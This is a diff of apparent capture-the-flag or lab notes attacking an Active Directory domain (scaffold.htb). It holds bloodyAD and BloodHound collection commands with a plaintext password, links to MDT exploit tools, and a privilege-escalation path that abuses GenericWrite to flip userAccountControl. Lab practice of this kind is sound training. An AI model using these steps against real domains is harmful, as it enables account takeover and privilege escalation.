@@ -33,3 +33,17 @@ KRB5CCNAME=j.harris.ccache bloodyAD --host dc.scaffold.htb -d scaffold.htb -k ge
 
 
 KRB5CCNAME=j.harris.ccache bloodhound-ce-python -d scaffold.htb -u j.harris -p 'Harr1sHelpdesk2026!Breach' -ns 10.129.246.248 --zip -c ALl
+
+# nxc ... -M get-desc-users
+# just seems like nxc --users
+# lookupsid.py j.harris@dc.scaffold.htb
+
+# MDT exploit 
+https://github.com/garrettfoster13/wtftp
+https://github.com/manbahadurthapa1248/MDT-XXE-exploit
+
+# Bloodhoud path 
+# Package_Developers -> Deploy_Operators -> Endpoint Remote Management -> Helpdesk 
+# -> Quarantined_Accounts -> Identity_Operations.
+
+# .wilson -> AddSelf on Helpdesk operator -> GenericWrite on m.carter -> flip userAccountControl
